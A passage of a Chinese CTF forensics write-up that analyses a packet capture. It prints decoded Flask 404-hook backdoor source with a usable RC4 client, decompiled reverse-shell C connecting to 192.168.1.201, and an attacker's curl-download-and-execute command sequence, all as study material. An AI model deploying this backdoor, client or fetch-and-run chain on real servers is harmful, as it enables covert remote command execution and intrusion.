class="built_in">len</span>(<span class="string">&quot;_)(b&#x27;&quot;</span>)</span><br><span class="line">    inner = cur[s:cur.rindex(<span class="string">&quot;&#x27;&quot;</span>)]         <span class="comment"># 取 b&#x27;...&#x27; 里的内容</span></span><br><span class="line">    cur = zlib.decompress(base64.b64decode(inner[::-<span class="number">1</span>])).decode(<span class="string">&#x27;utf-8&#x27;</span>, <span class="string">&#x27;replace&#x27;</span>)</span><br><span class="line">    <span class="built_in">print</span>(<span class="string">f&quot;layer <span class="subst">&#123;layer:2d&#125;</span>: <span class="subst">&#123;<span class="built_in">len</span>(cur)&#125;</span> B&quot;</span>)</span><br><span class="line"></span><br><span class="line"><span class="built_in">open</span>(<span class="string">&#x27;backdoor.py&#x27;</span>, <span class="string">&#x27;w&#x27;</span>, encoding=<span class="string">&#x27;utf-8&#x27;</span>).write(cur)</span><br></pre></td></tr></table></figure>
+
+<p>32 层剥完，得到 1082 字节的真身（其中 762 字节是最后一层壳，约 320 字节是后门逻辑）。</p>
+<h3 id="5-2-后门源码"><a href="#5-2-后门源码" class="headerlink" title="5.2 后门源码"></a>5.2 后门源码</h3><figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">global</span> exc_class</span><br><span class="line"><span class="keyword">global</span> code</span><br><span class="line"><span class="keyword">import</span> os, binascii</span><br><span class="line">exc_class, code = app._get_exc_class_and_code(<span class="number">404</span>)</span><br><span class="line">RC4_SECRET = <span class="string">b&#x27;v1p3r_5tr1k3_k3y&#x27;</span></span><br><span class="line"></span><br><span class="line"><span class="keyword">def</span> <span class="title function_">rc4_crypt</span>(<span class="params">data: <span class="built_in">bytes</span>, key: <span class="built_in">bytes</span></span>) -&gt; <span class="built_in">bytes</span>:</span><br><span class="line">    S = <span class="built_in">list</span>(<span class="built_in">range</span>(<span class="number">256</span>))</span><br><span class="line">    j = <span class="number">0</span></span><br><span class="line">    <span class="keyword">for</span> i <span class="keyword">in</span> <span class="built_in">range</span>(<span class="number">256</span>):</span><br><span class="line">        j = (j + S[i] + key[i % <span class="built_in">len</span>(key)]) % <span class="number">256</span></span><br><span class="line">        S[i], S[j] = S[j], S[i]</span><br><span class="line">    i = j = <span class="number">0</span></span><br><span class="line">    res = <span class="built_in">bytearray</span>()</span><br><span class="line">    <span class="keyword">for</span> char <span class="keyword">in</span> data:</span><br><span class="line">        i = (i + <span class="number">1</span>) % <span class="number">256</span></span><br><span class="line">        j = (j + S[i]) % <span class="number">256</span></span><br><span class="line">        S[i], S[j] = S[j], S[i]</span><br><span class="line">        res.append(char ^ S[(S[i] + S[j]) % <span class="number">256</span>])</span><br><span class="line">    <span class="keyword">return</span> <span class="built_in">bytes</span>(res)</span><br><span class="line"></span><br><span class="line"><span class="keyword">def</span> <span class="title function_">backdoor_handler</span>():</span><br><span class="line">    <span class="keyword">if</span> request.headers.get(<span class="string">&#x27;X-Token-Auth&#x27;</span>) != <span class="string">&#x27;3011aa21232beb7504432bfa90d32779&#x27;</span>:</span><br><span class="line">        <span class="keyword">return</span> <span class="string">&quot;Error&quot;</span></span><br><span class="line">    enc_hex_cmd = request.form.get(<span class="string">&#x27;data&#x27;</span>)</span><br><span class="line">    <span class="keyword">if</span> <span class="keyword">not</span> enc_hex_cmd:</span><br><span class="line">        <span class="keyword">return</span> <span class="string">&quot;&quot;</span></span><br><span class="line">    <span class="keyword">try</span>:</span><br><span class="line">        enc_cmd = binascii.unhexlify(enc_hex_cmd)</span><br><span class="line">        cmd = rc4_crypt(enc_cmd, RC4_SECRET).decode(<span class="string">&#x27;utf-8&#x27;</span>, errors=<span class="string">&#x27;ignore&#x27;</span>)</span><br><span class="line">        output_bytes = <span class="built_in">getattr</span>(os, <span class="string">&#x27;popen&#x27;</span>)(cmd).read().encode(<span class="string">&#x27;utf-8&#x27;</span>, errors=<span class="string">&#x27;ignore&#x27;</span>)</span><br><span class="line">        enc_output = rc4_crypt(output_bytes, RC4_SECRET)</span><br><span class="line">        <span class="keyword">return</span> binascii.hexlify(enc_output).decode()</span><br><span class="line">    <span class="keyword">except</span>:</span><br><span class="line">        <span class="keyword">return</span> <span class="string">&quot;Error&quot;</span></span><br><span class="line"></span><br><span class="line">app.error_handler_spec[<span class="literal">None</span>][code][exc_class] = <span class="keyword">lambda</span> error: backdoor_handler()</span><br></pre></td></tr></table></figure>
+
+<p>三个细节值得记：</p>
+<ol>
+<li><strong>挂在 404 上</strong>。<code>app.error_handler_spec[None][code][exc_class] = ...</code> 直接改写了 Flask 的错误处理器注册表，所以后门不占任何 URL——随便访问一个不存在的路径就会触发，正常业务页面完全不受影响，<code>/admin/logout</code> 之后依然存活。</li>
+<li><strong>双要素鉴权</strong>：请求头 <code>X-Token-Auth</code> + RC4 加密的命令，缺一不可。扫描器盲打只会拿到 <code>Error</code>。</li>
+<li><strong>命令通道是 <code>os.popen</code></strong>，回显同样 RC4 后 hex 编码返回，流量上看不到明文命令。</li>
+</ol>
+<p><img src="/img/snakebackdoor-1/c2-frame.png" alt="C2 帧结构"></p>
+<h3 id="5-3-后门客户端"><a href="#5-3-后门客户端" class="headerlink" title="5.3 后门客户端"></a>5.3 后门客户端</h3><figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># shell_client.py —— 与 pcap 中的 7 条命令等价的重放工具</span></span><br><span class="line"><span class="keyword">import</span> binascii, requests, sys</span><br><span class="line"></span><br><span class="line">KEY = <span class="string">b&#x27;v1p3r_5tr1k3_k3y&#x27;</span></span><br><span class="line">HDR = &#123;<span class="string">&quot;X-Token-Auth&quot;</span>: <span class="string">&quot;3011aa21232beb7504432bfa90d32779&quot;</span>&#125;</span><br><span class="line"></span><br><span class="line"><span class="keyword">def</span> <span class="title function_">rc4</span>(<span class="params">data, key</span>):</span><br><span class="line">    S = <span class="built_in">list</span>(<span class="built_in">range</span>(<span class="number">256</span>)); j = <span class="number">0</span></span><br><span class="line">    <span class="keyword">for</span> i <span class="keyword">in</span> <span class="built_in">range</span>(<span class="number">256</span>):</span><br><span class="line">        j = (j + S[i] + key[i % <span class="built_in">len</span>(key)]) % <span class="number">256</span></span><br><span class="line">        S[i], S[j] = S[j], S[i]</span><br><span class="line">    i = j = <span class="number">0</span>; out = <span class="built_in">bytearray</span>()</span><br><span class="line">    <span class="keyword">for</span> c <span class="keyword">in</span> data:</span><br><span class="line">        i = (i + <span class="number">1</span>) % <span class="number">256</span>; j = (j + S[i]) % <span class="number">256</span></span><br><span class="line">        S[i], S[j] = S[j], S[i]</span><br><span class="line">        out.append(c ^ S[(S[i] + S[j]) % <span class="number">256</span>])</span><br><span class="line">    <span class="keyword">return</span> <span class="built_in">bytes</span>(out)</span><br><span class="line"></span><br><span class="line"><span class="keyword">def</span> <span class="title function_">run</span>(<span class="params">cmd</span>):</span><br><span class="line">    hexcmd = binascii.hexlify(rc4(cmd.encode(), KEY)).decode()</span><br><span class="line">    r = requests.post(<span class="string">&quot;http://192.168.1.200:5000/x&quot;</span>, headers=HDR, data=&#123;<span class="string">&quot;data&quot;</span>: hexcmd&#125;)</span><br><span class="line">    <span class="keyword">return</span> rc4(binascii.unhexlify(r.text), KEY).decode(<span class="string">&#x27;utf-8&#x27;</span>, <span class="string">&#x27;replace&#x27;</span>)</span><br><span class="line"></span><br><span class="line"><span class="built_in">print</span>(run(sys.argv[<span class="number">1</span>]))</span><br></pre></td></tr></table></figure>
+
+<h2 id="六、第-4-问：木马投递与-C2-外联"><a href="#六、第-4-问：木马投递与-C2-外联" class="headerlink" title="六、第 4 问：木马投递与 C2 外联"></a>六、第 4 问：木马投递与 C2 外联</h2><h3 id="6-1-后门里发生的-7-条命令"><a href="#6-1-后门里发生的-7-条命令" class="headerlink" title="6.1 后门里发生的 7 条命令"></a>6.1 后门里发生的 7 条命令</h3><p>把抓包里的 <code>data=</code> 全部用 RC4 解出来（密钥同上），就是攻击者的完整操作序列：</p>
+<table>
+<thead>
+<tr>
+<th>帧号</th>
+<th>命令</th>
+<th>回显</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>29336</td>
+<td><code>id</code></td>
+<td><code>uid=0(root) gid=0(root)</code></td>
+</tr>
+<tr>
+<td>29414</td>
+<td><code>ls -al</code></td>
+<td>站点目录 <code>app.py</code> &#x2F; <code>templates</code> &#x2F; <code>venv</code></td>
+</tr>
+<tr>
+<td>30525</td>
+<td><code>curl 192.168.1.201:8080/shell.zip -o /tmp/123.zip</code></td>
+<td>—</td>
+</tr>
+<tr>
+<td>30822</td>
+<td><code>unzip -P nf2jd092jd01 -d /tmp /tmp/123.zip</code></td>
+<td><code>inflating: /tmp/shell</code></td>
+</tr>
+<tr>
+<td>30944</td>
+<td><code>mv /tmp/shell /tmp/python3.13</code></td>
+<td>—</td>
+</tr>
+<tr>
+<td>31113</td>
+<td><code>chmod +x /tmp/python3.13</code></td>
+<td>—</td>
+</tr>
+<tr>
+<td>31190</td>
+<td><code>/tmp/python3.13</code></td>
+<td>—</td>
+</tr>
+</tbody></table>
+<p><code>mv /tmp/shell /tmp/python3.13</code> 是伪装：进程名看起来像 Python 解释器，<code>ps</code> 一眼扫过去很容易被忽略。</p>
+<h3 id="6-2-shell-zip-与样本指纹"><a href="#6-2-shell-zip-与样本指纹" class="headerlink" title="6.2 shell.zip 与样本指纹"></a>6.2 shell.zip 与样本指纹</h3><p><code>shell.zip</code> 在抓包里没有直接传输（走的是 <code>192.168.1.201:8080</code>，未被镜像），但压缩包本身可以用已知密码解开——这也是这类题常见的「事后取证」路径：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">shell.zip        4,403 B   ZipCrypto（传统 PKWARE 加密）</span><br><span class="line">└─ shell        14,584 B   ELF64, PIE, stripped</span><br><span class="line">   SHA-256      8f660f5c0ac55a700067cd3aae6cf59683e6c05ca503869c4f35b28916ecf76e</span><br><span class="line">   .comment     GCC: (Debian 14.2.0-8) 14.2.0</span><br></pre></td></tr></table></figure>
+
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">import</span> zipfile</span><br><span class="line">z = zipfile.ZipFile(<span class="string">&#x27;shell.zip&#x27;</span>)</span><br><span class="line">z.setpassword(<span class="string">b&#x27;nf2jd092jd01&#x27;</span>)      <span class="comment"># 来自 unzip -P</span></span><br><span class="line"><span class="built_in">open</span>(<span class="string">&#x27;shell.bin&#x27;</span>, <span class="string">&#x27;wb&#x27;</span>).write(z.read(<span class="string">&#x27;shell&#x27;</span>))</span><br></pre></td></tr></table></figure>
+
+<h3 id="6-3-连接行为"><a href="#6-3-连接行为" class="headerlink" title="6.3 连接行为"></a>6.3 连接行为</h3><p>样本一跑起来，就出现了 pcap 里最干净的一条证据链：<code>frame 31192</code>，<code>192.168.1.200:59814 → 192.168.1.201:58782</code> 的 SYN，紧跟在执行命令之后 0.005 秒。</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">tshark -r attack.pcap -Y <span class="string">&#x27;tcp.flags.syn==1 &amp;&amp; tcp.flags.ack==0 &amp;&amp; frame.number&gt;31190&#x27;</span> \</span><br><span class="line">       -T fields -e frame.number -e frame.time_relative -e ip.src -e tcp.dstport</span><br><span class="line"><span class="comment"># 31192  378.346910  192.168.1.200  58782</span></span><br></pre></td></tr></table></figure>
+
+<p><code>58782 = 0xe59e</code>，正好等于样本里 <code>htons(0xe59e)</code> 的立即数——流量与样本互证。</p>
+<h3 id="6-4-顺手捞到的第二枚-flag"><a href="#6-4-顺手捞到的第二枚-flag" class="headerlink" title="6.4 顺手捞到的第二枚 flag"></a>6.4 顺手捞到的第二枚 flag</h3><p>C2 会话里第 4 条命令是 <code>cat /flag | tr &#39;1&#39; &#39;l&#39; | tr &#39;0&#39; &#39;O&#39;</code>，回显：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">flag&#123;6894c9ec-7l9b-46O5-82bf-4felde27738f&#125;</span><br></pre></td></tr></table></figure>
+
+<p>攻击者用 <code>tr</code> 把 <code>1</code> 换成了 <code>l</code>、<code>0</code> 换成了 <code>O</code>，所以真实内容是 <code>flag&#123;6894c9ec-****-****-****-4fe1de27738f&#125;</code>（中间段已打码，把回显里的 <code>l</code>&#x2F;<code>O</code> 换回 <code>1</code>&#x2F;<code>0</code> 即可）。这属于服务器上另一问的答案，本题不涉及。</p>
+<h2 id="七、第-5-问：木马逆向"><a href="#七、第-5-问：木马逆向" class="headerlink" title="七、第 5 问：木马逆向"></a>七、第 5 问：木马逆向</h2><h3 id="7-1-静态结构"><a href="#7-1-静态结构" class="headerlink" title="7.1 静态结构"></a>7.1 静态结构</h3><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line">ELF64  ET_DYN(PIE)  x86-64  入口 0x1140</span><br><span class="line">节表   .text 0x1140 +0xd12     .rodata 0x2000 +0x20c</span><br><span class="line">导入   socket connect inet_addr htons send recv</span><br><span class="line">       popen pclose fread fwrite srand rand memset strlen</span><br><span class="line">符号   已 strip，只剩 .dynsym 的 22 个导入符号</span><br></pre></td></tr></table></figure>
+
+<p>导入表本身就是行为摘要：<code>socket/connect</code> 反向连接、<code>popen/pclose</code> 执行命令、<code>srand/rand</code> 造密钥、<code>fread</code> 读回显。<strong>没有任何 <code>open/fopen/creat/write</code> 文件写入 API</strong>——这一点在 7.4 节回答「启动项」时是关键。</p>
+<p><code>main</code> 在 <code>0x19f5</code>，逻辑很短：</p>
+<figure class="highlight c"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br></pre></td><td class="code"><pre><span class="line">fd = socket(AF_INET, SOCK_STREAM, <span class="number">0</span>);</span><br><span class="line">addr.sin_family = <span class="number">2</span>;</span><br><span class="line">addr.sin_addr   = inet_addr(<span class="string">&quot;192.168.1.201&quot;</span>);   <span class="comment">// .rodata 0x21fc</span></span><br><span class="line">addr.sin_port   = htons(<span class="number">0xe59e</span>);                <span class="comment">// 58782</span></span><br><span class="line"><span class="keyword">if</span> (connect(fd, &amp;addr, <span class="number">16</span>) &lt; <span class="number">0</span>) &#123; close(fd); <span class="built_in">exit</span>(<span class="number">1</span>); &#125;</span><br><span class="line"></span><br><span class="line">read_exact(fd, &amp;seed_raw, <span class="number">4</span>);                   <span class="comment">// 4 字节握手 seed</span></span><br><span class="line">seed = bswap32(seed_raw);                       <span class="comment">// 0x34952046</span></span><br><span class="line">srand(seed);</span><br><span class="line"><span class="keyword">for</span> (i = <span class="number">0</span>; i &lt; <span class="number">4</span>; i++) *(<span class="type">uint32_t</span>*)&amp;key[i*<span class="number">4</span>] = rand();   <span class="comment">// 16 字节密钥</span></span><br><span class="line">key_expand(ctx_dec, key, MODE_DEC);</span><br><span class="line">key_expand(ctx_enc, key, MODE_ENC);</span><br><span class="line"></span><br><span class="line"><span class="keyword">while</span> (<span class="number">1</span>) &#123;</span><br><span class="line">    <span class="keyword">if</span> (read_exact(fd, &amp;len_raw, <span class="number">4</span>) != <span class="number">4</span>) <span class="keyword">break</span>;</span><br><span class="line">    n = bswap32(len_raw);</span><br><span class="line">    <span class="keyword">if</span> (n == <span class="number">0</span> || n &gt; <span class="number">0x1000</span> || n % <span class="number">16</span>) <span class="keyword">break</span>;</span><br><span class="line">    read_exact(fd, buf, n);</span><br><span class="line">    ecb_crypt(ctx_dec, buf, buf, n);            <span class="comment">// 解密命令</span></span><br><span class="line">    buf[n - buf[n<span class="number">-1</span>]] = <span class="number">0</span>;                      <span class="comment">// 按末字节去填充</span></span><br><span class="line">    <span class="keyword">if</span> ((fp = popen(buf, <span class="string">&quot;r&quot;</span>))) &#123;</span><br><span class="line">        len = fread(buf, <span class="number">1</span>, <span class="number">0xfff</span>, fp);</span><br><span class="line">        pclose(fp); buf[len] = <span class="number">0</span>;</span><br><span class="line">    &#125; <span class="keyword">else</span> &#123;</span><br><span class="line">        <span class="built_in">strcpy</span>(buf, <span class="string">&quot;popen failed\n&quot;</span>); len = <span class="built_in">strlen</span>(buf);</span><br><span class="line">    &#125;</span><br><span class="line">    plen = ((len &gt;&gt; <span class="number">4</span>) + <span class="number">1</span>) * <span class="number">16</span>;               <span class="comment">// 补齐到 16 的倍数</span></span><br><span class="line">    <span class="built_in">memset</span>(buf + len, plen - len, plen - len);  <span class="comment">// 末字节 = 填充长度</span></span><br><span class="line">    ecb_crypt(ctx_enc, buf, buf, plen);</span><br><span class="line">    send_all(fd, &amp;bswap32(plen), <span class="number">4</span>);</span><br><span class="line">    send_all(fd, buf, plen);</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+
+<h3 id="7-2-不是-AES，是「改造过的-SM4」"><a href="#7-2-不是-AES，是「改造过的-SM4」" class="headerlink" title="7.2 不是 AES，是「改造过的 SM4」"></a>7.2 不是 AES，是「改造过的 SM4」</h3><p><code>.rodata</code> 里的错误字符串写着：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">Error: Input length must be a multiple of 16 for ECB mode.</span><br></pre></td></tr></table></figure>
+
+<p>但把 <code>0x13b4</code>（密钥扩展）读一遍就露馅了——它在 <code>0x2120</code> 处 XOR 的四个常量是 <code>a3b1bac6 56aa3350 677d9197 b27022dc</code>，即<strong>国密 SM4 的 FK</strong>；<code>0x2140</code> 起的 32 个双字是 SM4 的 CK 表。所以它是 SM4 结构，报错文案是故意写的假线索。</p>
+<p>与 GB&#x2F;T 32907 标准 SM4 相比有三处改动：</p>
+<table>
+<thead>
+<tr>
+<th>项</th>
+<th>标准 SM4</th>
+<th>样本</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>S 盒</td>
+<td>国标 256 字节表</td>
+<td><code>0x2020</code> 起自定义表，<strong>76 字节不同</strong></td>
+</tr>
+<tr>
+<td>τ 变换字节序</td>
+<td><code>sbox(b0)&lt;&lt;24 | ... | sbox(b3)</code></td>
+<td><code>sbox(b0) | sbox(b1)&lt;&lt;8 | sbox(b2)&lt;&lt;16 | sbox(b3)&lt;&lt;24</code>（反转）</td>
+</tr>
+<tr>
+<td>T &#x2F; T’ 轮函数</td>
+<td><code>x^rol2^rol10^rol18^rol24</code> &#x2F; <code>x^rol13^rol23</code></td>
+<td>一致</td>
+</tr>
+</tbody></table>
+<p>所以直接用 <code>pycryptodome</code> 或 <code>gmssl</code> 解是解不出来的，必须按汇编复现。关键函数：</p>
+<ul>
+<li><code>0x1229</code> —— S 盒查表</li>
+<li><code>0x125e</code> —— T 变换（τ + 循环移位）</li>
+<li><code>0x1311</code> —— T’ 变换（密钥扩展用）</li>
+<li><code>0x13b4</code> —— 密钥扩展，<code>edx=1</code> 生成加密轮密钥，<code>edx=0</code> 生成解密轮密钥（逆序）</li>
+<li><code>0x15a9</code> —— 32 轮分组加密</li>
+<li><code>0x1860</code> —— ECB 封装（含长度校验与错误输出）</li>
+</ul>
+<h3 id="7-3-通信密钥是「算出来的」，不是硬编码"><a href="#7-3-通信密钥是「算出来的」，不是硬编码" class="headerlink" title="7.3 通信密钥是「算出来的」，不是硬编码"></a>7.3 通信密钥是「算出来的」，不是硬编码</h3><p>这是本题最容易卡住的地方：样本里<strong>没有</strong>硬编码的 16 字节密钥，密钥由服务器发来的 4 字节 seed 现场派生：</p>
+<figure class="highlight c"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">srand(<span class="number">0x34952046</span>);                  <span class="comment">// seed 来自握手首包</span></span><br><span class="line">k[<span class="number">0</span>] = rand();  k[<span class="number">1</span>] = rand();      <span class="comment">// 4 次 rand()，每次取低 32 位</span></span><br><span class="line">k[<span class="number">2</span>] = rand();  k[<span class="number">3</span>] = rand();      <span class="comment">// 按小端拼成 16 字节</span></span><br></pre></td></tr></table></figure>
+
+<p><code>rand()</code> 是 glibc 的 <code>random()</code>（TYPE_3 加法反馈，degree 31 &#x2F; sep 3），且 <code>srandom()</code> 后会<strong>丢弃 310 个输出</strong>。用 Python 复现并先用 <code>seed=1</code> 校验（首值应为 <code>1804289383</code>）：</p>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br></pre></td><td class="code"><pre><span class="line">MASK = <span class="number">0xffffffff</span></span><br><span class="line"></span><br><span class="line"><span class="keyword">class</span> <span class="title class_">GlibcRandom</span>:</span><br><span class="line">    <span class="keyword">def</span> <span class="title function_">__init__</span>(<span class="params">self, seed</span>):</span><br><span class="line">        <span class="keyword">if</span> seed == <span class="number">0</span>: seed = <span class="number">1</span></span><br><span class="line">        r = [<span class="number">0</span>] * <span class="number">31</span></span><br><span class="line">        r[<span class="number">0</span>] = seed &amp; MASK</span><br><span class="line">        <span class="keyword">for</span> i <span class="keyword">in</span> <span class="built_in">range</span>(<span class="number">1</span>, <span class="number">31</span>):</span><br><span class="line">            hi, lo = <span class="built_in">divmod</span>(r[i - <span class="number">1</span>], <span class="number">127773</span>)</span><br><span class="line">            w = <span class="number">16807</span> * lo - <span class="number">2836</span> * hi</span><br><span class="line">            <span class="keyword">if</span> w &lt; <span class="number">0</span>: w += <span class="number">2147483647</span></span><br><span class="line">            r[i] = w &amp; MASK</span><br><span class="line">        <span class="variable language_">self</span>.r, <span class="variable language_">self</span>.f, <span class="variable language_">self</span>.p = r, <span class="number">3</span>, <span class="number">0</span></span><br><span class="line">        <span class="keyword">for</span> _ <span class="keyword">in</span> <span class="built_in">range</span>(<span class="number">310</span>):        <span class="comment"># glibc 播种后丢弃 10*deg 个输出</span></span><br><span class="line">            <span class="variable language_">self</span>._step()</span><br><span class="line"></span><br><span class="line">    <span class="keyword">def</span> <span class="title function_">_step</span>(<span class="params">self</span>):</span><br><span class="line">        <span class="variable language_">self</span>.r[<span class="variable language_">self</span>.f] = (<span class="variable language_">self</span>.r[<span class="variable language_">self</span>.f] + <span class="variable language_">self</span>.r[<span class="variable language_">self</span>.p]) &amp; MASK</span><br><span class="line">        v = <span class="variable language_">self</span>.r[<span class="variable language_">self</span>.f]</span><br><span class="line">        <span class="variable language_">self</span>.f = (<span class="variable language_">self</span>.f + <span class="number">1</span>) % <span class="number">31</span></span><br><span class="line">        <span class="variable language_">self</span>.p = (<span class="variable language_">self</span>.p + <span class="number">1</span>) % <span class="number">31</span></span><br><span class="line">        <span class="keyword">return</span> v</span><br><span class="line"></span><br><span class="line">    <span class="keyword">def</span> <span class="title function_">rand</span>(<span class="params">self</span>):</span><br><span class="line">        <span class="keyword">return</span> (<span class="variable language_">self</span>._step() &gt;&gt; <span class="number">1</span>) &amp; <span class="number">0x7fffffff</span></span><br><span class="line"></span><br><span class="line"><span class="keyword">assert</span> [GlibcRandom(<span class="number">1</span>).rand() <span class="keyword">for</span> _ <span class="keyword">in</span> <span class="built_in">range</span>(<span class="number">1</span>)] == [<span class="number">1804289383</span>]   <span class="comment"># 自检</span></span><br><span class="line"></span><br><span class="line">g = GlibcRandom(<span class="number">0x34952046</span>)</span><br><span class="line">key = <span class="string">b&#x27;&#x27;</span>.join(g.rand().to_bytes(<span class="number">4</span>, <span class="string">&#x27;little&#x27;</span>) <span class="keyword">for</span> _ <span class="keyword">in</span> <span class="built_in">range</span>(<span class="number">4</span>))</span><br><span class="line"><span class="comment"># ac46fb610b313b4f32fc642d8834b456</span></span><br></pre></td></tr></table></figure>
+
+<p>于是整条链闭合了：<strong>seed 在流量里明文可见 → 密钥可算 → 命令与回显可解</strong>。</p>
+<h3 id="7-4-C2-会话与「启动项」"><a href="#7-4-C2-会话与「启动项」" class="headerlink" title="7.4 C2 会话与「启动项」"></a>7.4 C2 会话与「启动项」</h3><p>用上面的密钥解 <code>tcp.stream 1827</code>，得到攻击者在木马里的完整操作：</p>
+<table>
+<thead>
+<tr>
+<th>#</th>
+<th>命令</th>
+<th>回显</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>1</td>
+<td><code>pwd</code></td>
+<td><code>/tmp/app</code></td>
+</tr>
+<tr>
+<td>2</td>
+<td><code>id</code></td>
+<td><code>uid=0(root) gid=0(root) groups=0(root)</code></td>
+</tr>
+<tr>
+<td>3</td>
+<td><code>ls -al /</code></td>
+<td>根目录清单（含 <code>-rw-r--r-- 1 root root 43 flag</code>）</td>
+</tr>
+<tr>
+<td>4</td>
+<td><code>cat /flag | tr &#39;1&#39; &#39;l&#39; | tr &#39;0&#39; &#39;O&#39;</code></td>
+<td><code>flag&#123;6894c9ec-****-...&#125;</code></td>
+</tr>
+<tr>
+<td>5</td>
+<td><code>echo &quot;hach by hahahah&quot; &gt; /tmp/hacked</code></td>
+<td>—</td>
+</tr>
+<tr>
+<td>6</td>
+<td><code>exit</code></td>
+<td>—</td>
+</tr>
+</tbody></table>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># c2_decode.py 核心</span></span><br><span class="line"><span class="keyword">import</span> binascii, re, subprocess</span><br><span class="line"><span class="keyword">from</span> sm4_variant <span class="keyword">import</span> Cipher, load_sbox     <span class="comment"># 7.2 的复现实现</span></span><br><span class="line"><span class="keyword">from</span> glibc_rand <span class="keyword">import</span> GlibcRandom            <span class="comment"># 7.3 的复现实现</span></span><br><span class="line"></span><br><span class="line">seed = <span class="built_in">int</span>.from_bytes(s2c[:<span class="number">4</span>], <span class="string">&#x27;big&#x27;</span>)</span><br><span class="line">key  = <span class="string">b&#x27;&#x27;</span>.join(GlibcRandom(seed).rand().to_bytes(<span class="number">4</span>, <span class="string">&#x27;little&#x27;</span>) <span class="keyword">for</span> _ <span class="keyword">in</span> <span class="built_in">range</span>(<span class="number">4</span>))</span><br><span class="line">c    = Cipher(load_sbox(<span class="string">&#x27;shell.bin&#x27;</span>))</span><br><span class="line"></span><br><span class="line">i = <span class="number">4</span></span><br><span class="line"><span class="keyword">while</span> i + <span class="number">4</span> &lt;= <span class="built_in">len</span>(s2c):</span><br><span class="line">    n = <span class="built_in">int</span>.from_bytes(s2c[i:i+<span class="number">4</span>], <span class="string">&#x27;big&#x27;</span>); i += <span class="number">4</span></span><br><span class="line">    <span class="keyword">if</span> n == <span class="number">0</span> <span class="keyword">or</span> n % <span class="number">16</span>: <span class="keyword">break</span></span><br><span class="line">    pt = c.ecb_decrypt(key, s2c[i:i+n]); i += n</span><br><span 